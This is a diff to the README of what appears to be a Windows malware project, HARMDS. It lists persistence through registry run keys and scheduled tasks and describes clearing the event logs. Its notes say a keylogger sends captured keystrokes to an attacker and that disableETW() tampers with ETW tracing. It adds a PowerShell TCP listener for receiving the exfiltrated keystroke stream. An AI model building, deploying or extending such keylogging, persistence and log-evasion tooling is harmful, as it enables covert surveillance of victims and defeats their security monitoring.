@@ -34,7 +34,6 @@ Persistence is used so that the program can continue to run even if it is stoppe
 |---|---|---|
 |Boot or Logon Autostart Execution: Registry Run Keys / Startup Folder| The program will add a Registry run key under multiple hives.| T1547.001 |
 |Scheduled Task/Job: Scheduled Task|A scheduled task is created that runs on user logon and periodically checks the primary and backup persistence paths added. |T1053.005|
-|TODO: Create Account: Local Account| Adding a second account that will continue the program or have acess to start or restart a persistence mechanism. | T1136.001 |
 
 ![TaskSch Example](./img/taskSch.png)
 
@@ -116,10 +115,91 @@ This program backs up and clears the `Application`, `System`, and `Security` eve
 
 Clearing logs does not suppress future logging or erase every trace of the action. Windows records Security event **1102** when the Security log is cleared, while System event **104** records other log-clearing activity. Keep Windows Event Log enabled to preserve auditing. [learn.microsoft](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/event-1102)
 
+![FreeConsole in WinDbg](./img/evtClear.png)
+
+<sub><i>Figure 10. Event Viewer noting a cleared log.</i></sub>
+
 ## Final Notes
 
 **Tools Shown in the Readme:** DebugView from Sysinternals, WinDbg from Microsoft.
 
 **Resources Used to Build the Program:** Visual Studio, Microsoft's Krabs ETW wrapper, Microsoft Learn
+
+### Current Bugs / Notes
+- The keylogger will only send the data once the user hits [ENTER] or the max wait time is reached.
+- Sometimes the connection fails and the attacker will have to wait till HARMDS' next runtime to reestablish.
+- disableETW() does not rewrite ETW logic for currently running processes, only for processes started later with the bad instructions
+
+### Setting up a listener
+Powershell can be used to quickly set up a listener to test the program. This PS script was AI generated.
+
+```
+# Uses localhost and port 4444
+$ip = [System.Net.IPAddress]::Loopback
+$port = 4444
+$listener = [System.Net.Sockets.TcpListener]::new($ip, $port)
+
+function Decode-CPlusPlusStream {
+    param ([string]$RawLine)
+    
+    $sb = [System.Text.StringBuilder]::new()
+    $i = 0
+
+    while ($i -lt $RawLine.Length) {
+        # Match the leading decimal code
+        if ($RawLine.Substring($i) -match '^(\d+)') {
+            $numStr = $matches[1]
+            $code = [int]$numStr
+            $i += $numStr.Length
+
+            # Handle special non-printable/whitespace codes that don't have a trailing char
+            if ($code -eq 160) {
+                [void]$sb.Append(' ') # Convert NBSP (160) to normal space
+                continue
+            }
+            elseif ($code -eq 13) {
+                continue # Ignore trailing Carriage Return (\r)
+            }
+
+            # For printable ASCII (32-126), the C++ program appends the actual char right after the digits
+            if ($i -lt $RawLine.Length) {
+                [void]$sb.Append($RawLine[$i])
+                $i++
+            }
+        }
+        else {
+            # Fallback for any unexpected standalone character
+            [void]$sb.Append($RawLine[$i])
+            $i++
+        }
+    }
+
+    return $sb.ToString()
+}
+
+try {
+    $listener.Start()
+    Write-Host "Listening on localhost ($ip):$port..."
+
+    $client = $listener.AcceptTcpClient()
+    Write-Host "Client connected."
+
+    # Keep default UTF-8/ASCII StreamReader (single-byte)
+    $reader = [System.IO.StreamReader]::new($client.GetStream())
+
+    while (($line = $reader.ReadLine()) -ne $null) {
+        $cleanMessage = Decode-CPlusPlusStream -RawLine $line
+        Write-Host "Received: $cleanMessage"
+    }
+
+    Write-Host "Client disconnected."
+}
+finally {
+    if ($reader) { $reader.Dispose() }
+    if ($client) { $client.Dispose() }
+    $listener.Stop()
+}
+
+```
 
 ![HARMDS logo](./img/HARMDSlogo.png)
